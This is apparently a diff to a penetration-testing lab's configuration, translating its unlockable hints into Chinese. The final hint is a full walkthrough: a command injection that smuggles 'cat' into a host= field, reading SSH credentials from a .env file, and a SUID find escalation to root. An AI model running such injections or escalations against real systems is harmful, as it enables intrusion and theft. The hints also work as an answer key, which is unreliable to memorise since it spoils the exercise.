@@ -34,23 +34,23 @@ credentials: []
 
 hints:
   - text: |
-      Start with the perimeter server. Run nmap to discover services. The web
-      application has a diagnostic feature that accepts user input - test it
-      for injection vulnerabilities. Once you can execute commands, search for
-      credentials that connect to the core server.
+      从外围服务器开始。运行 nmap 发现服务。该 Web
+      应用有一个接受用户输入的诊断功能——测试它
+      是否存在注入漏洞。一旦可以执行命令，搜索
+      能连接到核心服务器的凭据。
     unlock_after_minutes: 20
   - text: |
-      The web server has command injection on /healthcheck (POST with host=
-      parameter). Inject commands to read files. Look in /var/www/nexus-app/
-      for configuration files containing SSH credentials for the core server.
-      Marker 1 is in /opt/nexus/assessment/marker1.txt on the perimeter server.
+      Web 服务器在 /healthcheck 上存在命令注入（带 host=
+      参数的 POST）。注入命令以读取文件。在 /var/www/nexus-app/
+      中寻找包含核心服务器 SSH 凭据的配置文件。
+      标记 1 在外围服务器的 /opt/nexus/assessment/marker1.txt 中。
     unlock_after_minutes: 35
   - text: |
-      Perimeter: curl -X POST http://<perimeter>/healthcheck -d "host=127.0.0.1;cat /opt/nexus/assessment/marker1.txt"
-      Then: cat /var/www/nexus-app/.env to find CORE_SSH_USER=deploy, CORE_SSH_PASS=N3xus_D3pl0y#
-      Core server: ssh deploy@<core> with the discovered password.
-      On the core server, find has SUID: find . -exec /bin/sh -p \; -quit
-      Marker 2: /home/deploy/marker2.txt, Marker 3: /root/marker3.txt
+      外围：curl -X POST http://<perimeter>/healthcheck -d "host=127.0.0.1;cat /opt/nexus/assessment/marker1.txt"
+      然后：cat /var/www/nexus-app/.env 以找到 CORE_SSH_USER=deploy、CORE_SSH_PASS=N3xus_D3pl0y#
+      核心服务器：ssh deploy@<core>，使用发现的密码。
+      在核心服务器上，find 带 SUID：find . -exec /bin/sh -p \; -quit
+      标记 2：/home/deploy/marker2.txt，标记 3：/root/marker3.txt
     unlock_after_minutes: 50
 
 topology:
